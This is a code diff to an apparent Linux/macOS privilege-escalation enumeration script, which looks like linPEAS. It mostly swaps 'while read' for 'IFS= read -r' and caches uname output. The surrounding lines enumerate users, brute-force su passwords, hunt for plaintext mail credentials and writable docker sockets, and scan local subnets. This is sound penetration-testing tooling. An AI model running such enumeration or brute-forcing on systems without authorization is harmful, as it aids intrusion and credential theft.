@@ -6,7 +6,7 @@ ADVISORY="This script should be used for authorized penetration testing and/or e
 ###########################################
 #-------) Checks pre-everything (---------#
 ###########################################
-if ([ -f /usr/bin/id ] && [ "$(/usr/bin/id -u)" -eq "0" ]) || [ "`whoami 2>/dev/null`" = "root" ]; then
+if ([ -f /usr/bin/id ] && [ "$(/usr/bin/id -u)" -eq "0" ]) || [ "$(whoami 2>/dev/null)" = "root" ]; then
   IAMROOT="1"
   MAXPATH_FIND_W="3"
 else
@@ -792,7 +792,7 @@ if [ "$AUTO_NETWORK_SCAN" ]; then
     fi
     select_nc
     local_ips=$( (ip a 2>/dev/null || ifconfig) | grep -Eo 'inet[^6]\S+[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}' | awk '{print $2}' | grep -E "^10\.|^172\.|^192\.168\.|^169\.254\.")
-    printf "%s\n" "$local_ips" | while read local_ip; do
+    printf "%s\n" "$local_ips" | while IFS= read -r local_ip; do
       if ! [ -z "$local_ip" ]; then
         print_3title "Discovering hosts in $local_ip/24"
         if [ "$PING" ] || [ "$FPING" ]; then
@@ -1345,7 +1345,7 @@ knw_usrs='_amavisd|_analyticsd|_appinstalld|_appleevents|_applepay|_appowner|_ap
 if [ "$MACPEAS" ]; then
   sh_usrs="ImPoSSssSiBlEee"
   nosh_usrs="ImPoSSssSiBlEee"
-  dscl . list /Users | while read uname; do
+  dscl . list /Users | while IFS= read -r uname; do
     ushell=$(dscl . -read "/Users/$uname" UserShell | cut -d " " -f2)
     if  grep -q \"$ushell\" /etc/shells; then sh_usrs="$sh_usrs|$uname"; else nosh_usrs="$nosh_usrs|$uname"; fi
   done
@@ -2307,7 +2307,7 @@ ns53264_running_package_is_fixed() {
   [ "$ns53264_fixed_pkg" = "yes" ]
 }
 checkNetSchedCVE202653264() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   ns53264_root="${ROOT_FOLDER:-/}"
   case "$ns53264_root" in
     */) ;;
@@ -2437,7 +2437,7 @@ ds74469_module_is_disabled() {
   return 1
 }
 checkDiagSpillCVE202674469() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   ds74469_root="${ROOT_FOLDER:-/}"
   case "$ds74469_root" in
     */) ;;
@@ -2553,7 +2553,7 @@ cs46243_kernel_is_fixed() {
   esac
 }
 checkCIFSwitchCVE202646243() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   cs46243_root="${ROOT_FOLDER:-/}"
   case "$cs46243_root" in
     */) ;;
@@ -3633,7 +3633,7 @@ ovspc_module_is_reachable() {
   return 1
 }
 checkOVSPageCacheCVE2026() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   ovspc_root="${ROOT_FOLDER:-/}"
   case "$ovspc_root" in
     */) ;;
@@ -4326,7 +4326,7 @@ nft23111_collect_package_status() {
   fi
 }
 checkNfTablesCVE202623111() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   nft23111_root="${ROOT_FOLDER:-/}"
   case "$nft23111_root" in
     */) ;;
@@ -4505,7 +4505,7 @@ af39964_upstream_status() {
   fi
 }
 checkAFALGConcurCVE202539964() {
-  [ "$(uname -s 2>/dev/null)" = Linux ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   af39964_root="${ROOT_FOLDER:-/}"
   [ "$af39964_root" = / ] || return 0 # uname describes the host, not an offline root.
   af39964_release="$(uname -r 2>/dev/null)"
@@ -4643,7 +4643,7 @@ lp_extract_upstream_version() {
 }
 
 checkLibblockdevCVE20256019() { (
-  [ "$(uname -s 2>/dev/null)" = Linux ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   bd6019_root="${ROOT_FOLDER:-/}"
   case "$bd6019_root" in */) ;; *) bd6019_root="$bd6019_root/" ;; esac
   bd6019_daemon=""
@@ -4710,7 +4710,7 @@ ud7867_fixed_dpkg_version() {
   esac
 }
 checkUDisksCVE20267867() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   ud7867_root="${ROOT_FOLDER:-/}"
   case "$ud7867_root" in
     */) ;;
@@ -4858,7 +4858,7 @@ xft80530_kernel_status() {
   fi
 }
 checkXFSTangoCVE202680530() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   xft80530_kernel="${1:-$(uname -r 2>/dev/null)}"
   xft80530_mount_file="${2:-/proc/self/mounts}"
   xft80530_os_release="${3:-/etc/os-release}"
@@ -5482,7 +5482,7 @@ pgbb_mount_options() {
 }
 
 checkSystemdWritableExecPaths() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   [ -z "${IAMROOT:-}" ] || return 0
   command -v systemctl >/dev/null 2>&1 || return 0
   # Active units provide the strongest signal: their configured executable is
@@ -5553,7 +5553,7 @@ checkSystemdWritableExecPaths() {
 }
 
 checkSystemdWritableDropins() {
-  [ "$(uname -s 2>/dev/null)" = "Linux" ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   [ -z "${IAMROOT:-}" ] || return 0
   [ "$(id -u 2>/dev/null)" != "0" ] || return 0
   command -v systemctl >/dev/null 2>&1 || return 0
@@ -5664,7 +5664,7 @@ rwpp_php_literal_includes() (
   done
 )
 checkRootWritableProcessPaths() {
-  [ "$(uname -s 2>/dev/null)" = Linux ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   rwpp_uid=$(id -u 2>/dev/null) || return 0
   [ "$rwpp_uid" != 0 ] || return 0
   rwpp_proc_root=${1:-/proc}
@@ -6749,7 +6749,7 @@ doas_get_package_details() {
     *duncaen/opendoas*|*:opendoas:*|*:*:opendoas) doas_package_implementation="opendoas" ;;
     *slicer69/doas*) doas_package_implementation="slicer69" ;;
   esac
-  if [ "$(uname -s 2>/dev/null)" = "OpenBSD" ]; then
+  if [ "${_UNAME_S}" = "OpenBSD" ]; then
     doas_package_implementation="openbsd"
   fi
 }
@@ -6899,7 +6899,7 @@ checkNeedrestartCVE202448990() {
 }
 
 checkPamAllowActiveCVE20256018() { (
-  [ "$(uname -s 2>/dev/null)" = Linux ] || return 0
+  [ "${_UNAME_S}" = "Linux" ] || return 0
   pa6018_root="${ROOT_FOLDER:-/}"
   case "$pa6018_root" in */) ;; *) pa6018_root="$pa6018_root/" ;; esac
   pa6018_os="${pa6018_root}etc/os-release"
@@ -7688,7 +7688,7 @@ print_list "is linuxONE? ................... "$NC
 ( (uname -a | grep "s390x" >/dev/null 2>&1) && echo "Yes" || echo_not_found "s390x")
 #-- SY) grsecurity
 print_list "grsecurity present? ............ "$NC
-( (uname -r | grep "\-grsec" >/dev/null 2>&1 || grep "grsecurity" /etc/sysctl.conf >/dev/null 2>&1) && echo "Yes" || echo_not_found "grsecurity")
+( (printf '%s\n' "${_UNAME_R}" | grep -q "\-grsec" 2>/dev/null || grep -q "grsecurity" /etc/sysctl.conf 2>/dev/null) && echo "Yes" || echo_not_found "grsecurity")
 #-- SY) PaX
 print_list "PaX bins present? .............. "$NC
 (command -v paxctl-ng paxctl >/dev/null 2>&1 && echo "Yes" || echo_not_found "PaX")
@@ -7858,7 +7858,7 @@ if [ -z "$SEARCH_IN_FOLDER" ] && { [ -z "$ROOT_FOLDER" ] || [ "$ROOT_FOLDER" = /
 fi
 #-- SY) Running in a virtual environment
 print_list "Is this a virtual machine? ..... "$NC
-hypervisorflag=$(grep flags /proc/cpuinfo 2>/dev/null | grep hypervisor)
+hypervisorflag=$(grep -E "^flags.*hypervisor" /proc/cpuinfo 2>/dev/null)
 if [ "$(command -v systemd-detect-virt 2>/dev/null || echo -n '')" ]; then
     detectedvirt=$(systemd-detect-virt)
     if [ "$hypervisorflag" ]; then printf $RED"Yes ($detectedvirt)"$NC; else printf $GREEN"No"$NC; fi
@@ -10689,7 +10689,7 @@ if ! [ "$SEARCH_IN_FOLDER" ]; then
     print_ps | grep -v 'sed-Es' | sed -${E} "s,$Wfolders,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN}," | sed -${E} "s,$nosh_usrs,${SED_BLUE}," | sed -${E} "s,$rootcommon,${SED_GREEN}," | sed -${E} "s,$knw_usrs,${SED_GREEN}," | sed "s,$USER,${SED_LIGHT_MAGENTA}," | sed "s,root,${SED_RED}," | sed -${E} "s,$processesVB,${SED_RED_YELLOW},g" | sed "s,$processesB,${SED_RED}," | sed -${E} "s,$processesDump,${SED_RED},"
     pslist=$(print_ps)
   else
-    (ps fauxwww || ps auxwww | sort ) 2>/dev/null | grep -v "\[" | grep -v "%CPU" | while read psline; do
+    (ps fauxwww || ps auxwww | sort ) 2>/dev/null | grep -v "\[" | grep -v "%CPU" | while IFS= read -r psline; do
       echo "$psline"  | sed -${E} "s,$Wfolders,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN}," | sed -${E} "s,$nosh_usrs,${SED_BLUE}," | sed -${E} "s,$rootcommon,${SED_GREEN}," | sed -${E} "s,$knw_usrs,${SED_GREEN}," | sed "s,$USER,${SED_LIGHT_MAGENTA}," | sed "s,root,${SED_RED}," | sed -${E} "s,$processesVB,${SED_RED_YELLOW},g" | sed "s,$processesB,${SED_RED}," | sed -${E} "s,$processesDump,${SED_RED},"
       if [ "$(command -v capsh || echo -n '')" ] && ! echo "$psline" | grep -q "root"; then
         cpid=$(echo "$psline" | awk '{print $2}')
@@ -11574,7 +11574,7 @@ cron_process_args_probe() {
         '\''
         # Reuse the same bounded helper text for the Linux AppImage search-path
         # lead. No image tool is executed: a crafted CWD could load code on run.
-        if [ "$(uname -s 2>/dev/null)" = Linux ]; then
+        if [ "${_UNAME_S}" = "Linux" ]; then
           printf "%s\n" "$helper_text" | awk '\''
             NR > 32 || length($0) > 512 { exit }
             /^[[:space:]]*(#|$)/ { next }
@@ -14428,7 +14428,7 @@ get_open_ports() {
     print_2title "Active Ports" "T1049"
     print_info "https://book.hacktricks.wiki/en/linux-hardening/network-information/local-network-and-socket-triage.html#loopback-and-local-service-enumeration"
     lp_freebsd_netstat=
-    if command -v netstat >/dev/null 2>&1 && [ "$(uname -s 2>/dev/null)" = FreeBSD ]; then
+    if command -v netstat >/dev/null 2>&1 && [ "${_UNAME_S}" = "FreeBSD" ]; then
         lp_freebsd_netstat=1
         lp_freebsd_listeners=$(lp_freebsd_tcp_listeners)
     fi
@@ -14620,7 +14620,7 @@ check_listening_port() {
     local service=$2
     local count=0
     # Check both IPv4 and IPv6
-    count=$(netstat -na 2>/dev/null | grep LISTEN | grep -E 'tcp4|tcp6' | grep "*.${port}" | wc -l)
+    count=$(netstat -na 2>/dev/null | grep -cE "LISTEN.*(tcp4|tcp6).*\*\.${port}" 2>/dev/null || echo 0)
     echo "$count"
 }
 # Function to get sharing services status
@@ -18781,7 +18781,7 @@ sudo_freebsd_pkg_repo_review() {
   [ -n "$1" ] || return 0
   [ ! -L /etc/pkg ] && [ ! -L /etc/pkg/FreeBSD.conf ] &&
     [ -f /etc/pkg/FreeBSD.conf ] && [ -r /etc/pkg/FreeBSD.conf ] || return 0
-  [ "$(uname -s 2>/dev/null)" = FreeBSD ] || return 0
+  [ "${_UNAME_S}" = "FreeBSD" ] || return 0
   [ -w /etc/hosts ] || return 0
   sudo_pkg_repo_rules=$(printf '%s\n' "$1" | LC_ALL=C awk '
     NR > 3000 || length($0) > 2048 { partial = 1; exit }
@@ -19089,7 +19089,7 @@ if [ -n "$doas_bin" ] || [ "$doas_conf_found" = "yes" ]; then
       elif [ "$doas_package_implementation" = "unknown" ] && [ -n "$doas_upstream_version" ] && doas_version_lt "$doas_upstream_version" "6.2"; then
         echo "Old doas version detected; if this is the slicer69 portable implementation, review CVE-2019-15900 and CVE-2019-15901" | sed -${E} "s,.*,${SED_RED_YELLOW},g"
       fi
-      if [ "$(uname -s 2>/dev/null)" = "Linux" ] && \
+      if [ "${_UNAME_S}" = "Linux" ] && \
          { [ "$doas_package_implementation" = "opendoas" ] || [ "$doas_package_implementation" = "unknown" ]; } && \
          [ -n "$doas_upstream_version" ] && doas_version_le "$doas_upstream_version" "6.8.2"; then
         if [ -r /proc/sys/dev/tty/legacy_tiocsti ]; then
@@ -19359,7 +19359,7 @@ fi
 if check_mitre_filter "T1087.001"; then
 print_2title "Users with console" "T1087.001"
 if [ "$MACPEAS" ]; then
-  dscl . list /Users | while read un; do
+  dscl . list /Users | while IFS= read -r un; do
     ushell=$(dscl . -read "/Users/$un" UserShell | cut -d " " -f2)
     if grep -q "$ushell" /etc/shells; then #Shell user
       dscl . -read "/Users/$un" UserShell RealName RecordName Password NFSHomeDirectory 2>/dev/null | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN}," | sed "s,$USER,${SED_LIGHT_MAGENTA}," | sed "s,root,${SED_RED},"
@@ -19369,7 +19369,7 @@ if [ "$MACPEAS" ]; then
 else
   no_shells=$(grep -Ev "sh$" /etc/passwd 2>/dev/null | cut -d ':' -f 7 | sort | uniq)
   unexpected_shells=""
-  printf "%s\n" "$no_shells" | while read f; do
+  printf "%s\n" "$no_shells" | while IFS= read -r f; do
     if [ -x "$f" ]; then
       if [ "$TIMEOUT" ]; then
         if $TIMEOUT 1 "$f" -c 'whoami' 2>/dev/null | grep -q "$USER"; then
@@ -19386,7 +19386,7 @@ else
   if [ "$unexpected_shells" ]; then
     printf "%s" "These unexpected binaries are acting like shells:\n$unexpected_shells" | sed -${E} "s,/.*,${SED_RED},g"
     echo "Unexpected users with shells:"
-    printf "%s\n" "$unexpected_shells" | while read f; do
+    printf "%s\n" "$unexpected_shells" | while IFS= read -r f; do
       if [ "$f" ]; then
         grep -E "${f}$" /etc/passwd | sed -${E} "s,/.*,${SED_RED},g"
       fi
@@ -19400,9 +19400,9 @@ fi
 if check_mitre_filter "T1087.001,T1069.001"; then
 print_2title "All users & groups" "T1087.001,T1069.001"
 if [ "$MACPEAS" ]; then
-  dscl . list /Users | while read i; do id $i;done 2>/dev/null | sort | sed -${E} "s,$groupsB,${SED_RED},g" | sed -${E} "s,$groupsVB,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,root,${SED_RED}," | sed -${E} "s,$knw_grps,${SED_GREEN},g"
+  dscl . list /Users | while IFS= read -r i; do id $i;done 2>/dev/null | sort | sed -${E} "s,$groupsB,${SED_RED},g" | sed -${E} "s,$groupsVB,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,root,${SED_RED}," | sed -${E} "s,$knw_grps,${SED_GREEN},g"
 else
-  cut -d":" -f1 /etc/passwd 2>/dev/null| while read i; do id $i;done 2>/dev/null | sort | sed -${E} "s,$groupsB,${SED_RED},g" | sed -${E} "s,$groupsVB,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,root,${SED_RED}," | sed -${E} "s,$knw_grps,${SED_GREEN},g"
+  cut -d":" -f1 /etc/passwd 2>/dev/null| while IFS= read -r i; do id $i;done 2>/dev/null | sort | sed -${E} "s,$groupsB,${SED_RED},g" | sed -${E} "s,$groupsVB,${SED_RED},g" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN},g" | sed "s,$USER,${SED_LIGHT_MAGENTA},g" | sed -${E} "s,$nosh_usrs,${SED_BLUE},g" | sed -${E} "s,$knw_usrs,${SED_GREEN},g" | sed "s,root,${SED_RED}," | sed -${E} "s,$knw_grps,${SED_GREEN},g"
 fi
 echo ""
 
@@ -19476,7 +19476,7 @@ if command -v lastlog >/dev/null 2>&1; then
 fi
 EXISTS_FINGER="$(command -v finger 2>/dev/null || echo -n '')"
 if [ "$MACPEAS" ] && [ "$EXISTS_FINGER" ]; then
-  dscl . list /Users | while read un; do
+  dscl . list /Users | while IFS= read -r un; do
     ushell=$(dscl . -read "/Users/$un" UserShell | cut -d " " -f2)
     if grep -q "$ushell" /etc/shells; then #Shell user
       finger "$un" | sed -${E} "s,$sh_usrs,${SED_LIGHT_CYAN}," | sed -${E} "s,$nosh_usrs,${SED_BLUE}," | sed -${E} "s,$knw_usrs,${SED_GREEN}," | sed "s,$USER,${SED_LIGHT_MAGENTA}," | sed "s,root,${SED_RED},"
@@ -19513,7 +19513,7 @@ if ! [ "$FAST" ] && ! [ "$SUPERFAST" ] && [ "$TIMEOUT" ] && ! [ "$IAMROOT" ]; th
   POSSIBE_SU_BRUTE=$(check_if_su_brute);
   if [ "$POSSIBE_SU_BRUTE" ]; then
     SHELLUSERS=$(cat /etc/passwd 2>/dev/null | grep -i "sh$" | cut -d ":" -f 1)
-    printf "%s\n" "$SHELLUSERS" | while read u; do
+    printf "%s\n" "$SHELLUSERS" | while IFS= read -r u; do
       echo "  Bruteforcing user $u..."
       su_brute_user_num "$u" $PASSTRY
     done
@@ -19604,12 +19604,12 @@ fi
 if check_mitre_filter "T1574"; then
 if [ "$MACPEAS" ]; then
     print_2title "Writable Installed Applications" "T1574"
-    system_profiler SPApplicationsDataType | grep "Location:" | cut -d ":" -f 2 | cut -c2- | while read f; do
+    system_profiler SPApplicationsDataType | grep "Location:" | cut -d ":" -f 2 | cut -c2- | while IFS= read -r f; do
         if [ -w "$f" ]; then
             echo "$f is writable" | sed -${E} "s,.*,${SED_RED},g"
         fi
     done
-    system_profiler SPFrameworksDataType | grep "Location:" | cut -d ":" -f 2 | cut -c2- | while read f; do
+    system_profiler SPFrameworksDataType | grep "Location:" | cut -d ":" -f 2 | cut -c2- | while IFS= read -r f; do
         if [ -w "$f" ]; then
             echo "$f is writable" | sed -${E} "s,.*,${SED_RED},g"
         fi
@@ -19769,11 +19769,11 @@ if [ "$PSTORAGE_APACHE_NGINX" ] || [ "$DEBUG" ]; then
     lp_apache_piped_log_check
     lp_remco_apache_template_check
     print_3title 'PHP exec extensions'
-    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"sites-enabled$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sites-enabled"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "sites-enabled$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sites-enabled$,${SED_RED},"; find "$f" -name "*" | while read ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "#|^[[:space:]]*([Cc][Uu][Ss][Tt][Oo][Mm][Ll][Oo][Gg]|[Ee][Rr][Rr][Oo][Rr][Ll][Oo][Gg]|[Tt][Rr][Aa][Nn][Ss][Ff][Ee][Rr][Ll][Oo][Gg])[[:space:]]+[^[:space:]]?\\|" | sed -${E} "s,AuthType|AuthName|AuthUserFile|ServerName|ServerAlias|DocumentRoot|AllowOverride|ProxyPass|ProxyPassReverse|RemoteIPHeader|SetEnvIf.*X-Forwarded|ErrorDocument|server-status|command on|^[[:space:]]*[Aa][Ss][Ss][Ii][Gg][Nn][Uu][Ss][Ee][Rr][Ii][Dd][[:space:]]+[[:alnum:]_.-]+[[:space:]]+[[:alnum:]_.-]+([[:space:]]|$),${SED_RED},g"; done; echo "";done; echo "";
-    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"000-default\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "000-default.conf"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "000-default\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,000-default\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "#|^[[:space:]]*([Cc][Uu][Ss][Tt][Oo][Mm][Ll][Oo][Gg]|[Ee][Rr][Rr][Oo][Rr][Ll][Oo][Gg]|[Tt][Rr][Aa][Nn][Ss][Ff][Ee][Rr][Ll][Oo][Gg])[[:space:]]+[^[:space:]]?\\|" | sed -${E} "s,AuthType|AuthName|AuthUserFile|ServerName|ServerAlias|DocumentRoot|AllowOverride|ProxyPass|ProxyPassReverse|RemoteIPHeader|SetEnvIf.*X-Forwarded|ErrorDocument|server-status|^[[:space:]]*[Aa][Ss][Ss][Ii][Gg][Nn][Uu][Ss][Ee][Rr][Ii][Dd][[:space:]]+[[:alnum:]_.-]+[[:space:]]+[[:alnum:]_.-]+([[:space:]]|$),${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"php\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "php.ini"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "php\.ini$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,php\.ini$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E '^[[:space:]]*(allow_[[:alnum:]_]*|disable_functions|open_basedir)[[:space:]]*=' | grep -Ev "^;" | sed -${E} "s,^[[:space:]]*allow_[[:alnum:]_]*[[:space:]]*=[[:space:]]*On,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"nginx\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nginx.conf"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "nginx\.conf$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nginx\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "#" | sed -${E} "s,location.*.php$|$uri|$document_uri|proxy_intercept_errors.*on|proxy_hide_header.*|merge_slashes.*on|resolver.*|proxy_pass|fastcgi_pass|alias|try_files|internal|location.+[a-zA-Z0-9][^/]\s+\{|map|proxy_set_header.*Upgrade.*http_upgrade|proxy_set_header.*Connection.*http_connection,${SED_RED},g"; done; echo "";
-    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"nginx$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nginx"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "nginx$" | while read f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nginx$,${SED_RED},"; find "$f" -name "*.conf" | while read ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "#" | sed -${E} "s,location.*.php$|$uri|$document_uri|proxy_intercept_errors.*on|proxy_hide_header.*|merge_slashes.*on|resolver.*|proxy_pass|fastcgi_pass|alias|try_files|internal|location.+[a-zA-Z0-9][^/]\s+\{|map|proxy_set_header.*Upgrade.*http_upgrade|proxy_set_header.*Connection.*http_connection,${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"sites-enabled$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "sites-enabled"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "sites-enabled$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,sites-enabled$,${SED_RED},"; find "$f" -name "*" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.*,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "#|^[[:space:]]*([Cc][Uu][Ss][Tt][Oo][Mm][Ll][Oo][Gg]|[Ee][Rr][Rr][Oo][Rr][Ll][Oo][Gg]|[Tt][Rr][Aa][Nn][Ss][Ff][Ee][Rr][Ll][Oo][Gg])[[:space:]]+[^[:space:]]?\\|" | sed -${E} "s,AuthType|AuthName|AuthUserFile|ServerName|ServerAlias|DocumentRoot|AllowOverride|ProxyPass|ProxyPassReverse|RemoteIPHeader|SetEnvIf.*X-Forwarded|ErrorDocument|server-status|command on|^[[:space:]]*[Aa][Ss][Ss][Ii][Gg][Nn][Uu][Ss][Ee][Rr][Ii][Dd][[:space:]]+[[:alnum:]_.-]+[[:space:]]+[[:alnum:]_.-]+([[:space:]]|$),${SED_RED},g"; done; echo "";done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"000-default\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "000-default.conf"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "000-default\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,000-default\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "#|^[[:space:]]*([Cc][Uu][Ss][Tt][Oo][Mm][Ll][Oo][Gg]|[Ee][Rr][Rr][Oo][Rr][Ll][Oo][Gg]|[Tt][Rr][Aa][Nn][Ss][Ff][Ee][Rr][Ll][Oo][Gg])[[:space:]]+[^[:space:]]?\\|" | sed -${E} "s,AuthType|AuthName|AuthUserFile|ServerName|ServerAlias|DocumentRoot|AllowOverride|ProxyPass|ProxyPassReverse|RemoteIPHeader|SetEnvIf.*X-Forwarded|ErrorDocument|server-status|^[[:space:]]*[Aa][Ss][Ss][Ii][Gg][Nn][Uu][Ss][Ee][Rr][Ii][Dd][[:space:]]+[[:alnum:]_.-]+[[:space:]]+[[:alnum:]_.-]+([[:space:]]|$),${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"php\.ini$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "php.ini"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "php\.ini$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,php\.ini$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -E '^[[:space:]]*(allow_[[:alnum:]_]*|disable_functions|open_basedir)[[:space:]]*=' | grep -Ev "^;" | sed -${E} "s,^[[:space:]]*allow_[[:alnum:]_]*[[:space:]]*=[[:space:]]*On,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"nginx\.conf$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nginx.conf"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "nginx\.conf$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nginx\.conf$,${SED_RED},"; cat "$f" 2>/dev/null | grep -IEv "^$" | grep -Ev "#" | sed -${E} "s,location.*.php$|$uri|$document_uri|proxy_intercept_errors.*on|proxy_hide_header.*|merge_slashes.*on|resolver.*|proxy_pass|fastcgi_pass|alias|try_files|internal|location.+[a-zA-Z0-9][^/]\s+\{|map|proxy_set_header.*Upgrade.*http_upgrade|proxy_set_header.*Connection.*http_connection,${SED_RED},g"; done; echo "";
+    if ! [ "`echo \"$PSTORAGE_APACHE_NGINX\" | grep -E \"nginx$\"`" ]; then if [ "$DEBUG" ]; then echo_not_found "nginx"; fi; fi; printf "%s" "$PSTORAGE_APACHE_NGINX" | grep -E "nginx$" | while IFS= read -r f; do ls -ld "$f" 2>/dev/null | sed -${E} "s,nginx$,${SED_RED},"; find "$f" -name "*.conf" | while IFS= read -r ff; do ls -ld "$ff" | sed -${E} "s,.conf,${SED_RED},"; cat "$ff" 2>/dev/null | grep -IEv "^$" | grep -Ev "#" | sed -${E} "s,location.*.php$|$uri|$document_uri|proxy_intercept_errors.*on|proxy_hide_header.*|merge_slashes.*on|resolver.*|proxy_pass|fastcgi_pass|alias|try_files|internal|location.+[a-zA-Z0-9][^/]\s+\{|map|proxy_set_header.*Upgrade.*http_upgrade|proxy_set_header.*Connection.*http_connection,${SED_RED},g"; done; echo "";done; echo "";
 fi
 
 
@@ -20115,7 +20115,7 @@ if check_mitre_filter "T1613"; then
 if [ "$PSTORAGE_DOCKER" ] || [ "$DEBUG" ]; then
   print_2title "Searching docker files (limit 70)" "T1613"
   print_info "https://book.hacktricks.wiki/en/linux-hardening/containers-namespaces/container-security/index.html"
-  printf "%s\n" "$PSTORAGE_DOCKER" | head -n 70 | while read f; do
+  printf "%s\n" "$PSTORAGE_DOCKER" | head -n 70 | while IFS= read -r f; do
     ls -l "$f" 2>/dev/null
     if ! [ "$IAMROOT" ] && [ -S "$f" ] && [ -w "$f" ]; then
       echo "Docker related socket ($f) is writable" | sed -${E} "s,.*,${SED_RED_YELLOW},"
@@ -20134,7 +20134,7 @@ if [ "$dovecotpass" ] || [ "$DEBUG" ]; then
   if [ -z "$dovecotpass" ]; then
     echo_not_found "dovecot credentials"
   else
-    printf "%s\n" "$dovecotpass" | while read d; do
+    printf "%s\n" "$dovecotpass" | while IFS= read -r d; do
       df=$(echo $d |cut -d ':' -f1)
       dp=$(echo $d |cut -d ':' -f2-)
       echo "Found possible PLAIN text creds in $df"
@@ -20152,87 +20152,87 @@ if ! [ "$SEARCH_IN_FOLDER" ]; then
 fi
